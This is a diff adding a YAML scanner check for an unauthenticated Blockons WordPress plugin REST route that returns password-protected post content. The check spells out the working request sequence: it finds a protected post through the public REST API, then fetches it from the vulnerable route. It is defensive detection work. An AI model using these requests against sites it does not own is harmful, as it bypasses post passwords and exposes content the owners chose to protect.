@@ -1,0 +1,159 @@
+# Blockons GET blcns/v1/post/{id} is open to everyone and returns the raw content of password-protected posts.
+# Checked on the real 1.2.20 (latest release): protected content returned, private and draft posts refused.
+# The route exists since 1.1.04.
+uid: 92bf9149-cb52-4cc2-a770-b0dc6aec0d57
+name: "Blockons plugin password-protected post disclosure"
+description: "The Blockons WordPress plugin, releases 1.1.04 to 1.2.20, has a REST route that returns the content of any post that is neither private nor a draft to visitors who are not logged in, password-protected posts included. The test finds a protected post or page in the public WordPress REST API and asks the plugin route for it; content coming back confirms the disclosure, and the content is not stored in the finding. When the site has no protected entry, the test reports an affected release read from the plugin readme.txt. Only read requests are sent."
+category: exposure
+cves: []
+severity: medium
+confidence_base: 0.30
+tags: [wordpress, wordpress-plugin, blockons, exposure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/blockons/"
+
+steps:
+  - id: init-info
+    action: set_var
+    var_name: info
+    var_value: {found: false, affected: false, prefix: "", version: ""}
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: readme
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/blockons/readme.txt"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: "!info.found"
+    store_as: page
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/blog", "/wp"]
+
+  - id: parse-readme
+    action: script
+    condition: "!info.found"
+    store_as: info
+    code: |
+      let out = info;
+      let b = if type_of(page.body) == "string" { page.body } else { "" };
+      if page.status == 200 && egrep("(?m)^\\x{FEFF}?=== *Blockons\\b", b) != "" {
+        out.found = true;
+        out.prefix = dir;
+        let m = eregmatch("(?mi)^Stable tag:[ \\t]*([0-9]+(\\.[0-9]+){1,3})[ \\t\\r]*$", b);
+        if type_of(m) == "array" && m.len() >= 2 {
+          let p = split(m[1], ".");
+          let n = 0;
+          for i in 0..3 { n = n * 1000 + (if i < p.len() { int(p[i]) } else { 0 }); }
+          out.version = m[1];
+          out.affected = n >= 1001004 && n <= 1002020;
+        }
+      }
+      page = #{status: 0, body: ""};
+      out
+
+  - id: init-list
+    action: set_var
+    var_name: list
+    var_value: {status: 0, body: ""}
+    loop:
+      var: once
+      count: 1
+
+  - id: init-target
+    action: set_var
+    var_name: target
+    var_value: ""
+
+  - id: init-post
+    action: set_var
+    var_name: post
+    var_value: {status: 0, body: ""}
+
+  # ?rest_route= answers with or without pretty permalinks
+  - id: protected-list
+    action: http_request
+    method: GET
+    path: "{{info.prefix}}/?rest_route=/wp/v2/{{kind}}&per_page=100&_fields=id,content"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'info.affected && target == ""'
+    store_as: list
+    loop:
+      var: kind
+      over: ["posts", "pages"]
+
+  - id: pick
+    action: script
+    store_as: target
+    code: |
+      let b = if type_of(list.body) == "string" { list.body } else { "" };
+      let out = target;
+      if out == "" && list.status == 200 {
+        let m = eregmatch("\\{\"id\":([0-9]+),\"content\":\\{\"rendered\":\"[^\"]*\",(\"block_version\":[0-9]+,)?\"protected\":true", b);
+        if type_of(m) == "array" && m.len() >= 2 { out = m[1]; }
+      }
+      list = #{status: 0, body: ""};
+      out
+
+  - id: fetch-post
+    action: http_request
+    method: GET
+    path: "{{info.prefix}}/?rest_route=/blcns/v1/post/{{id}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    store_as: post
+    loop:
+      var: id
+      over_expr: 'if target != "" { [target] } else { [] }'
+
+  - id: judge
+    action: script
+    store_as: leaked
+    loop:
+      var: once
+      count: 1
+    code: |
+      let b = if type_of(post.body) == "string" { post.body } else { "" };
+      target != "" && post.status == 200 && ereg("\\{\"id\":" + target + ",\"title\":\"[^\\n]*?\",\"content\":\"[^\"]", b)
+
+  - id: report-content
+    action: match
+    source: leaked
+    pattern: "^true$"
+    condition: "leaked == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Blockons gives the content of password-protected posts to anonymous visitors"
+        description: "The blcns/v1/post route returned the content of a post that WordPress protects with a password, to a request without a login or password."
+        remediation: "Deactivate the Blockons plugin, or block the blcns/v1/post route for anonymous visitors, until a release that checks the post password is published."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "GET {{info.prefix}}/?rest_route=/blcns/v1/post/{{target}} returns the content of an entry that the WordPress REST API marks as protected"
+
+  - id: report-version
+    action: match
+    source: info.affected
+    pattern: "^true$"
+    condition: "info.affected"
+    on_match:
+      stop: true
+      finding:
+        title: "Blockons release exposing password-protected posts"
+        description: "The plugin readme announces release {{info.version}}, whose post route does not check post passwords. No protected entry was available to confirm it."
+        remediation: "Deactivate the Blockons plugin, or block the blcns/v1/post route for anonymous visitors, until a release that checks the post password is published."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "{{info.prefix}}/wp-content/plugins/blockons/readme.txt: Stable tag {{info.version}}"
